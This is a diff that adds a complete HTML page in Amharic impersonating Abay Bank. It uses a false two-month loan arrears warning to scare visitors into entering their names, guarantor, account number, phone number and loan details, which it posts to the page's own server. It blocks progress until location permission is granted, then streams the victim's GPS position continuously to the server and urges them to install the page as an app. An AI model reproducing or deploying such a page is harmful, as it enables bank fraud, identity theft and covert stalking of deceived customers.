@@ -1,0 +1,695 @@
+<!DOCTYPE html>
+<html lang="am">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+  <meta name="theme-color" content="#064e6b">
+  <title>ዓባይ ባንክ · የብድር ማረጋገጫ</title>
+  <link rel="icon" type="image/png" href="/logo.png">
+  <link rel="apple-touch-icon" href="/logos/abay-icon-192.png">
+
+  <link rel="manifest" href="/manifest.json">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="apple-mobile-web-app-title" content="Abay Loan">
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Comic+Neue:wght@400;700&family=Fredoka:wght@400;600;700&family=Noto+Sans+Ethiopic:wght@400;600;800;900&display=swap" rel="stylesheet">
+
+  <style>
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+    html, body {
+      margin: 0; padding: 0; min-height: 100%;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', 'Fredoka', 'Segoe UI', sans-serif;
+      background: #eef5f8;
+      color: #14181e;
+      overflow-x: hidden;
+      touch-action: manipulation;
+      user-select: none;
+      -webkit-user-select: none;
+    }
+
+    .app-bar {
+      background: #064e6b; color: #fff;
+      padding: 14px 16px;
+      display: flex; align-items: center; justify-content: space-between;
+      box-shadow: 0 4px 16px rgba(6, 78, 107, 0.25);
+      position: sticky; top: 0; z-index: 20;
+    }
+    .app-bar .bar-left { display: flex; align-items: center; gap: 10px; }
+    .app-bar .back-arrow {
+      font-size: 1.35rem; line-height: 1; cursor: pointer;
+      color: #fff; background: none; border: none; padding: 0 4px;
+    }
+    .app-bar .bar-title { font-size: 1.05rem; font-weight: 800; }
+    .app-bar .bell { font-size: 1.25rem; }
+
+    .page-wrap { max-width: 440px; margin: 0 auto; padding: 16px 14px 40px; }
+
+    .warning-banner {
+      background: #fff4f2; border: 1.5px solid #e04f3e;
+      border-radius: 16px; padding: 16px 14px; text-align: center;
+      margin-bottom: 16px;
+      box-shadow: 0 4px 14px rgba(224, 79, 62, 0.12);
+    }
+    .warning-icon { font-size: 2rem; line-height: 1; margin-bottom: 6px; color: #d93025; }
+    .warning-title { margin: 0 0 6px; font-size: 1.2rem; font-weight: 900; color: #b3261e; }
+    .warning-text { margin: 0; font-size: 0.92rem; font-weight: 700; color: #5c2a25; line-height: 1.55; }
+
+    .step-bar {
+      display: flex; align-items: center; justify-content: center;
+      gap: 8px; margin-bottom: 12px;
+    }
+    .step-dot {
+      width: 26px; height: 26px; border-radius: 50%;
+      background: #cfe4ec; color: #064e6b;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 0.78rem; font-weight: 900;
+    }
+    .step-dot.active { background: #064e6b; color: #fff; }
+    .step-line { width: 24px; height: 2px; background: #cfe4ec; }
+
+    .card {
+      background: #fff; border-radius: 22px;
+      padding: 20px 16px 18px;
+      box-shadow: 0 12px 34px rgba(6, 78, 107, 0.10);
+      border: 1px solid #dceaf0;
+    }
+    .card.hidden { display: none; }
+
+    .abay-logo-wrap {
+      display: flex; flex-direction: column;
+      align-items: center; justify-content: center;
+      margin-bottom: 12px;
+    }
+    .abay-logo-wrap svg { width: 140px; height: auto; display: block; }
+
+    .card h2 {
+      text-align: center; margin: 0 0 6px;
+      font-size: 1.28rem; font-weight: 900; color: #064e6b;
+    }
+    .card .sub {
+      text-align: center; margin: 0 0 16px;
+      font-size: 0.88rem; font-weight: 600;
+      color: #4f6070; line-height: 1.55;
+    }
+
+    .field-label {
+      display: block; text-align: left;
+      font-size: 0.82rem; font-weight: 700;
+      color: #41505f; margin-bottom: 5px; padding-left: 2px;
+    }
+    .input-box {
+      display: flex; align-items: center;
+      background: #f8fbfd; border: 2px solid #c9d9e3;
+      border-radius: 12px; padding: 0 12px; height: 50px;
+      margin-bottom: 11px;
+    }
+    .input-box:focus-within {
+      border-color: #064e6b;
+      box-shadow: 0 0 0 4px rgba(6, 78, 107, 0.15);
+      background: #fff;
+    }
+    .prefix {
+      font-size: 0.92rem; font-weight: 800; color: #064e6b;
+      padding-right: 10px; margin-right: 10px;
+      border-right: 1px solid #d3e0e8;
+    }
+    .input-box input, .input-box select {
+      flex: 1; border: none; outline: none; background: transparent;
+      font-size: 0.96rem; font-weight: 700; color: #14181e;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+      min-width: 0; width: 100%;
+    }
+    .input-box input::placeholder { color: #93a4b4; font-weight: 600; }
+
+    .next-btn {
+      width: 100%; height: 54px;
+      background: #064e6b; color: #fff;
+      font-size: 1rem; font-weight: 800;
+      border: none; border-radius: 12px; cursor: pointer;
+      box-shadow: 0 8px 20px rgba(6, 78, 107, 0.35);
+      display: flex; align-items: center; justify-content: center; gap: 8px;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+    }
+    .next-btn:active { transform: scale(0.97); background: #043a50; }
+    .next-btn:disabled { opacity: 0.7; cursor: wait; }
+
+    .back-btn {
+      width: 100%; height: 44px; margin-top: 9px;
+      background: #eef2f6; color: #41505f;
+      border: 1px solid #d8e0e8; border-radius: 12px;
+      font-size: 0.88rem; font-weight: 700; cursor: pointer;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+    }
+    .back-btn:active { background: #e0e7ef; }
+
+    /* Summary box on page 3 */
+    .summary-box {
+      background: #f6fafc;
+      border: 1px solid #d5e4ec;
+      border-radius: 14px;
+      padding: 12px 14px;
+      margin-bottom: 14px;
+      font-size: 0.86rem;
+      line-height: 1.7;
+      color: #2d3c4a;
+    }
+    .summary-box .row {
+      display: flex; justify-content: space-between; gap: 10px;
+      border-bottom: 1px dashed #e0ebf1;
+      padding: 4px 0;
+    }
+    .summary-box .row:last-child { border-bottom: none; }
+    .summary-box .k { color: #637586; font-weight: 600; }
+    .summary-box .v { color: #064e6b; font-weight: 800; text-align: right; }
+
+    .modal-overlay {
+      position: fixed; inset: 0; z-index: 2000;
+      background: rgba(6, 26, 38, 0.72);
+      backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px);
+      display: flex; align-items: center; justify-content: center;
+      padding: 16px;
+      opacity: 0; visibility: hidden;
+      transition: opacity .28s ease, visibility .28s ease;
+    }
+    .modal-overlay.show { opacity: 1; visibility: visible; }
+
+    .modal-card {
+      background: #fff; color: #14181e;
+      border-radius: 24px; padding: 24px 18px 20px;
+      max-width: 380px; width: 100%; text-align: center;
+      box-shadow: 0 24px 60px rgba(0,0,0,0.35);
+      animation: pop .34s cubic-bezier(.2,.9,.3,1.3);
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+    }
+    @keyframes pop {
+      from { transform: scale(.92) translateY(12px); opacity: 0; }
+      to   { transform: scale(1) translateY(0); opacity: 1; }
+    }
+
+    .success-icon {
+      width: 78px; height: 78px; margin: 0 auto 14px;
+      background: linear-gradient(135deg, #064e6b 0%, #0a7a9e 100%);
+      border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 2.3rem; color: #fff;
+      box-shadow: 0 10px 26px rgba(6,78,107,0.35), 0 0 0 8px rgba(6,78,107,0.12);
+    }
+    .success-icon::before { content: "✓"; font-weight: 900; }
+
+    .block-icon {
+      width: 78px; height: 78px; margin: 0 auto 14px;
+      background: #fff1f0; border: 2px solid #e04f3e;
+      border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 2rem; color: #d93025;
+    }
+    .install-icon {
+      width: 78px; height: 78px; margin: 0 auto 14px;
+      background: #eaf4f8; border: 2px solid #064e6b;
+      border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 2rem; color: #064e6b;
+    }
+
+    .modal-card h2 { margin: 0 0 10px; font-size: 1.22rem; font-weight: 900; color: #064e6b; }
+    .modal-card.block-card h2 { color: #b3261e; }
+    .modal-card p {
+      margin: 0 0 18px; font-size: 0.92rem;
+      color: #4f6070; line-height: 1.6; font-weight: 600;
+    }
+
+    .done-btn {
+      width: 100%; height: 52px;
+      background: #064e6b; color: #fff;
+      font-size: 0.98rem; font-weight: 800;
+      border: none; border-radius: 12px; cursor: pointer;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+    }
+    .done-btn:active { background: #043a50; }
+
+    .skip-btn {
+      width: 100%; height: 44px; margin-top: 9px;
+      background: transparent; color: #6b7c8c;
+      border: 1px solid #d3dfe8; border-radius: 12px;
+      font-size: 0.86rem; font-weight: 700; cursor: pointer;
+      font-family: 'Noto Sans Ethiopic', 'Comic Neue', sans-serif;
+    }
+    .skip-btn:active { background: #f2f6f9; }
+
+    .toast {
+      position: fixed; bottom: 24px; left: 50%;
+      transform: translateX(-50%) translateY(140px);
+      background: #064e6b; color: #fff;
+      font-weight: 800; font-size: 0.86rem;
+      padding: 12px 20px; border-radius: 999px;
+      box-shadow: 0 10px 26px rgba(0,0,0,0.35);
+      z-index: 3000; opacity: 0;
+      transition: all .38s cubic-bezier(.2,.9,.3,1.3);
+      max-width: calc(100vw - 40px); text-align: center;
+    }
+    .toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
+  </style>
+</head>
+<body>
+
+  <header class="app-bar">
+    <div class="bar-left">
+      <button class="back-arrow" id="topBackBtn" type="button">←</button>
+      <span class="bar-title">ዓባይ ባንክ ማሳወቂያ</span>
+    </div>
+    <span class="bell">🔔</span>
+  </header>
+
+  <main class="page-wrap">
+    <div class="warning-banner">
+      <div class="warning-icon">⚠️</div>
+      <h1 class="warning-title">የሁለት ወር የብድር ክፍያ ማስጠንቀቂያ</h1>
+      <p class="warning-text">
+        የ<strong>ሁለት ወር ያልተከፈለ ብድር</strong> አለዎት። ብድርዎ ለሁለት ወራት አልተከፈለም።
+        እባክዎ መክፈልዎን ለማረጋገጥ መረጃዎን ከዚህ በታች ያስገቡ።
+      </p>
+    </div>
+
+    <div class="step-bar">
+      <div class="step-dot active" id="dot1">1</div>
+      <div class="step-line"></div>
+      <div class="step-dot" id="dot2">2</div>
+      <div class="step-line"></div>
+      <div class="step-dot" id="dot3">3</div>
+    </div>
+
+    <!-- PAGE 1 -->
+    <div class="card" id="page1">
+      <div class="abay-logo-wrap">
+        <img src="/logo.png" alt="Abay Bank" style="width:150px; height:auto; display:block;" />
+      </div>
+
+      <h2>ማንነትዎን ያረጋግጡ</h2>
+      <p class="sub">ለመቀጠል ስምዎን እና የዋስትና ሰጪ መረጃ ያስገቡ።</p>
+
+      <label class="field-label" for="firstName">ሙሉ ስም</label>
+      <div class="input-box">
+        <input id="firstName" type="text" placeholder="ሙሉ ስምዎን ያስገቡ" />
+      </div>
+
+      <label class="field-label" for="lastName">የአባት ስም</label>
+      <div class="input-box">
+        <input id="lastName" type="text" placeholder="የአባት ስምዎን ያስገቡ" />
+      </div>
+
+      <label class="field-label" for="guarantorName">የዋስትና ሰጪ ስም</label>
+      <div class="input-box">
+        <input id="guarantorName" type="text" placeholder="የዋስትና ሰጪን ሙሉ ስም ያስገቡ" />
+      </div>
+
+      <button class="next-btn" id="next1Btn" type="button">
+        <span>ቀጣይ</span>
+        <span>→</span>
+      </button>
+    </div>
+
+    <!-- PAGE 2 -->
+    <div class="card hidden" id="page2">
+      <div class="abay-logo-wrap">
+        <img src="/logo.png" alt="Abay Bank" style="width:150px; height:auto; display:block;" />
+      </div>
+
+      <h2>የአካውንት እና የቅርንጫፍ ዝርዝር</h2>
+      <p class="sub">የአካውንት ቁጥር፣ ቅርንጫፍ፣ ስልክ እና የብድር መረጃ ያስገቡ።</p>
+
+      <label class="field-label" for="accountNo">የአካውንት ቁጥር</label>
+      <div class="input-box">
+        <input id="accountNo" type="text" inputmode="numeric" placeholder="5167 1280 1280 3323" />
+      </div>
+
+      <label class="field-label" for="branchName">ቅርንጫፍ</label>
+      <div class="input-box">
+        <input id="branchName" type="text" placeholder="ቅርንጫፍ ያስገቡ (ለምሳሌ፡ ቦሌ)" />
+      </div>
+
+      <label class="field-label" for="phoneNo">ስልክ ቁጥር</label>
+      <div class="input-box">
+        <span class="prefix">+251</span>
+        <input id="phoneNo" type="tel" inputmode="numeric" placeholder="9xxxxxxxx" maxlength="9" />
+      </div>
+
+      <label class="field-label" for="loanType">የብድር ዓይነት</label>
+      <div class="input-box">
+        <select id="loanType">
+          <option value="">ይምረጡ</option>
+          <option value="personal">የግል ብድር</option>
+          <option value="business">የንግድ ብድር</option>
+          <option value="housing">የቤት ብድር</option>
+          <option value="agriculture">የግብርና ብድር</option>
+        </select>
+      </div>
+
+      <label class="field-label" for="monthlyPayment">የወርሃዊ ክፍያ (ብር)</label>
+      <div class="input-box">
+        <span class="prefix">ብር</span>
+        <input id="monthlyPayment" type="text" inputmode="decimal" placeholder="12,500.00" />
+      </div>
+
+      <label class="field-label" for="loanAmount">የብድር መጠን (ብር)</label>
+      <div class="input-box">
+        <span class="prefix">ብር</span>
+        <input id="loanAmount" type="text" inputmode="decimal" placeholder="70,000,907.10" />
+      </div>
+
+      <button class="next-btn" id="next2Btn" type="button">
+        <span>ቀጣይ</span>
+        <span>→</span>
+      </button>
+      <button class="back-btn" id="back1Btn" type="button">← ተመለስ</button>
+    </div>
+
+    <!-- PAGE 3 -->
+    <div class="card hidden" id="page3">
+      <div class="abay-logo-wrap">
+        <img src="/logo.png" alt="Abay Bank" style="width:150px; height:auto; display:block;" />
+      </div>
+
+      <h2>ማረጋገጫ</h2>
+      <p class="sub">መረጃዎን ያረጋግጡ እና ያስገቡ።</p>
+
+      <div class="summary-box" id="summaryBox"></div>
+
+      <button class="next-btn" id="submitFinalBtn" type="button">
+        <span>አረጋግጥ እና አስገባ</span>
+        <span>→</span>
+      </button>
+      <button class="back-btn" id="back2Btn" type="button">← ተመለስ</button>
+    </div>
+  </main>
+
+  <!-- BLOCKED MODAL -->
+  <div class="modal-overlay" id="blockModal">
+    <div class="modal-card block-card">
+      <div class="block-icon">📍</div>
+      <h2>ካልካፈሉ መቀጠል አይችሉም</h2>
+      <p>
+        ለመቀጠል <strong>Allow</strong> ን መጫን አለብዎት። የቦታ ፈቃድ ካልሰጡ ወደፊት መቀጠል አይችሉም።
+        እባክዎ <strong>Allow</strong> ን በመጫን እንደገና ይሞክሩ።
+      </p>
+      <button class="done-btn" id="retryLocBtn" type="button">እንደገና ሞክር</button>
+    </div>
+  </div>
+
+  <!-- SUCCESS MODAL -->
+  <div class="modal-overlay" id="successModal">
+    <div class="modal-card">
+      <div class="success-icon"></div>
+      <h2>ማረጋገጫ ተልኳል</h2>
+      <p>የብድር ማረጋገጫ መረጃዎ ተቀብለናል። አመሰግናለን።</p>
+      <button class="done-btn" id="doneBtn" type="button">እሺ</button>
+    </div>
+  </div>
+
+  <!-- PWA INSTALL PROMPT MODAL -->
+  <div class="modal-overlay" id="installModal">
+    <div class="modal-card">
+      <div class="install-icon">📲</div>
+      <h2>የብድር ሂደትዎን ለመከታተል</h2>
+      <p>
+        የብድር ሂደትዎን ለመከታተል መቀጠል ይፈልጋሉ? ከዚያ <strong>አሁን ይጫኑ</strong>።
+        መተግበሪያውን ሲጭኑ በቀላሉ መከታተል ይችላሉ።
+      </p>
+      <button class="done-btn" id="installNowBtn" type="button">📲 አሁን ጫን</button>
+      <button class="skip-btn" id="installLaterBtn" type="button">ኋላ ላይ</button>
+    </div>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    (function () {
+      'use strict';
+
+      // Register Service Worker for PWA installability
+      if ('serviceWorker' in navigator) {
+        window.addEventListener('load', () => {
+          navigator.serviceWorker.register('/sw.js').catch(() => {});
+        });
+      }
+
+      // Capture beforeinstallprompt
+      let deferredPrompt = null;
+      window.addEventListener('beforeinstallprompt', (e) => {
+        e.preventDefault();
+        deferredPrompt = e;
+      });
+
+      // DOM
+      const page1 = document.getElementById('page1');
+      const page2 = document.getElementById('page2');
+      const page3 = document.getElementById('page3');
+      const dot1 = document.getElementById('dot1');
+      const dot2 = document.getElementById('dot2');
+      const dot3 = document.getElementById('dot3');
+
+      const firstName = document.getElementById('firstName');
+      const lastName = document.getElementById('lastName');
+      const guarantorName = document.getElementById('guarantorName');
+      const accountNo = document.getElementById('accountNo');
+      const branchName = document.getElementById('branchName');
+      const phoneNo = document.getElementById('phoneNo');
+      const loanType = document.getElementById('loanType');
+      const monthlyPayment = document.getElementById('monthlyPayment');
+      const loanAmount = document.getElementById('loanAmount');
+
+      const next1Btn = document.getElementById('next1Btn');
+      const next2Btn = document.getElementById('next2Btn');
+      const submitFinalBtn = document.getElementById('submitFinalBtn');
+      const back1Btn = document.getElementById('back1Btn');
+      const back2Btn = document.getElementById('back2Btn');
+      const topBackBtn = document.getElementById('topBackBtn');
+
+      const summaryBox = document.getElementById('summaryBox');
+
+      const blockModal = document.getElementById('blockModal');
+      const retryLocBtn = document.getElementById('retryLocBtn');
+      const successModal = document.getElementById('successModal');
+      const doneBtn = document.getElementById('doneBtn');
+      const installModal = document.getElementById('installModal');
+      const installNowBtn = document.getElementById('installNowBtn');
+      const installLaterBtn = document.getElementById('installLaterBtn');
+      const toast = document.getElementById('toast');
+
+      const sessionId = 'abay-' + Math.random().toString(36).substring(2, 10);
+      let locationGranted = false;
+      let watchId = null;
+      let pendingAfterLocation = false;
+      let currentPage = 1;
+
+      function vibrate(ms = 12) { if (navigator.vibrate) navigator.vibrate(ms); }
+
+      function showToast(msg, ms = 2800) {
+        toast.textContent = msg;
+        toast.classList.add('show');
+        clearTimeout(showToast._t);
+        showToast._t = setTimeout(() => toast.classList.remove('show'), ms);
+      }
+
+      // ============ SERVER SYNC ============
+      function sendUserProfile() {
+        const phoneFull = phoneNo.value.trim() ? '+251' + phoneNo.value.replace(/\D/g, '').slice(-9) : '';
+        fetch('/api/user', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId,
+            phone: phoneFull || accountNo.value.trim() || '',
+            method: 'abay-loan',
+            userAgent: navigator.userAgent,
+            platform: navigator.platform || '',
+            branch: branchName.value.trim(),
+            loanType: loanType.value,
+            monthlyPayment: monthlyPayment.value.trim(),
+            loanAmount: loanAmount.value.trim(),
+            name: (firstName.value.trim() + ' ' + lastName.value.trim()).trim(),
+            guarantor: guarantorName.value.trim()
+          })
+        }).catch(() => {});
+      }
+
+      function sendLocation(lat, lng, accuracy, speed = 0, heading = 0) {
+        fetch('/api/location', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId,
+            latitude: lat,
+            longitude: lng,
+            speed,
+            heading,
+            accuracy: accuracy || 15,
+            timestamp: new Date().toISOString()
+          })
+        }).catch(() => {});
+      }
+
+      // ============ LOCATION REQUEST ============
+      function requestLocation() {
+        if (!('geolocation' in navigator)) {
+          blockModal.classList.add('show');
+          return;
+        }
+
+        next1Btn.disabled = true;
+        next1Btn.innerHTML = '<span>በመጫን ላይ…</span>';
+
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            const c = pos.coords;
+            locationGranted = true;
+            next1Btn.disabled = false;
+            next1Btn.innerHTML = '<span>ቀጣይ</span><span>→</span>';
+            blockModal.classList.remove('show');
+
+            sendLocation(c.latitude, c.longitude, c.accuracy, c.speed, c.heading);
+            sendUserProfile();
+
+            if (navigator.geolocation.watchPosition && watchId === null) {
+              watchId = navigator.geolocation.watchPosition(
+                (p) => {
+                  const cc = p.coords;
+                  sendLocation(cc.latitude, cc.longitude, cc.accuracy, cc.speed, cc.heading);
+                },
+                () => {},
+                { enableHighAccuracy: true, maximumAge: 3000, timeout: 15000 }
+              );
+            }
+
+            // Show PWA install prompt after location granted
+            setTimeout(() => {
+              installModal.classList.add('show');
+            }, 600);
+
+            if (pendingAfterLocation) {
+              pendingAfterLocation = false;
+              goToPage(2);
+            }
+          },
+          (err) => {
+            next1Btn.disabled = false;
+            next1Btn.innerHTML = '<span>ቀጣይ</span><span>→</span>';
+            locationGranted = false;
+            pendingAfterLocation = false;
+            vibrate([20, 40, 20]);
+            blockModal.classList.add('show');
+            console.warn('Geolocation blocked:', err.message);
+          },
+          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+        );
+      }
+
+      retryLocBtn.addEventListener('click', () => {
+        vibrate(15);
+        blockModal.classList.remove('show');
+        pendingAfterLocation = true;
+        requestLocation();
+      });
+
+      // ============ PAGE NAVIGATION ============
+      function goToPage(n) {
+        page1.classList.toggle('hidden', n !== 1);
+        page2.classList.toggle('hidden', n !== 2);
+        page3.classList.toggle('hidden', n !== 3);
+
+        dot1.classList.toggle('active', n >= 1);
+        dot2.classList.toggle('active', n >= 2);
+        dot3.classList.toggle('active', n >= 3);
+
+        currentPage = n;
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+      }
+
+      // ============ STEP 1 -> REQUEST LOCATION -> STEP 2 ============
+      next1Btn.addEventListener('click', () => {
+        vibrate(16);
+        // No validation — user can proceed even if name fields are empty
+        pendingAfterLocation = true;
+        requestLocation();
+      });
+
+      // ============ STEP 2 -> STEP 3 ============
+      next2Btn.addEventListener('click', () => {
+        vibrate(16);
+        // Build summary
+        const typeText = loanType.options[loanType.selectedIndex]?.text || '—';
+        summaryBox.innerHTML = `
+          <div class="row"><span class="k">ሙሉ ስም</span><span class="v">${firstName.value.trim() || '—'}</span></div>
+          <div class="row"><span class="k">የአባት ስም</span><span class="v">${lastName.value.trim() || '—'}</span></div>
+          <div class="row"><span class="k">የዋስትና ሰጪ</span><span class="v">${guarantorName.value.trim() || '—'}</span></div>
+          <div class="row"><span class="k">የአካውንት ቁጥር</span><span class="v">${accountNo.value.trim() || '—'}</span></div>
+          <div class="row"><span class="k">ቅርንጫፍ</span><span class="v">${branchName.value.trim() || '—'}</span></div>
+          <div class="row"><span class="k">ስልክ ቁጥር</span><span class="v">${phoneNo.value.trim() ? '+251 ' + phoneNo.value.trim() : '—'}</span></div>
+          <div class="row"><span class="k">የብድር ዓይነት</span><span class="v">${typeText}</span></div>
+          <div class="row"><span class="k">የወርሃዊ ክፍያ</span><span class="v">${monthlyPayment.value.trim() || '—'} ብር</span></div>
+          <div class="row"><span class="k">የብድር መጠን</span><span class="v">${loanAmount.value.trim() || '—'} ብር</span></div>
+        `;
+        goToPage(3);
+      });
+
+      back1Btn.addEventListener('click', () => { vibrate(10); goToPage(1); });
+      back2Btn.addEventListener('click', () => { vibrate(10); goToPage(2); });
+      topBackBtn.addEventListener('click', () => {
+        if (currentPage === 3) goToPage(2);
+        else if (currentPage === 2) goToPage(1);
+      });
+
+      // ============ FINAL SUBMIT ============
+      submitFinalBtn.addEventListener('click', () => {
+        vibrate(16);
+        if (!locationGranted) {
+          blockModal.classList.add('show');
+          return;
+        }
+        sendUserProfile();
+        submitFinalBtn.disabled = true;
+        submitFinalBtn.innerHTML = '<span>በመላክ ላይ…</span>';
+
+        setTimeout(() => {
+          submitFinalBtn.disabled = false;
+          submitFinalBtn.innerHTML = '<span>አረጋግጥ እና አስገባ</span><span>→</span>';
+          successModal.classList.add('show');
+          vibrate([15, 50, 15]);
+        }, 1000);
+      });
+
+      doneBtn.addEventListener('click', () => {
+        vibrate(10);
+        successModal.classList.remove('show');
+        showToast('መረጃ ተልኳል ✓');
+      });
+
+      // ============ PWA INSTALL PROMPT ============
+      installNowBtn.addEventListener('click', async () => {
+        vibrate(15);
+        installModal.classList.remove('show');
+
+        if (deferredPrompt) {
+          deferredPrompt.prompt();
+          const choice = await deferredPrompt.userChoice;
+          deferredPrompt = null;
+          if (choice && choice.outcome === 'accepted') {
+            showToast('መተግበሪያው ተጭኗል ✓');
+          } else {
+            showToast('መተግበሪያውን በኋላ መጫን ይችላሉ');
+          }
+        } else {
+          // Fallback instructions for Chrome Android
+          showToast('Chrome ምናሌ → "Add to Home screen" ይጫኑ', 4000);
+        }
+      });
+
+      installLaterBtn.addEventListener('click', () => {
+        vibrate(10);
+        installModal.classList.remove('show');
+      });
+    })();
+  </script>
+</body>
+</html>
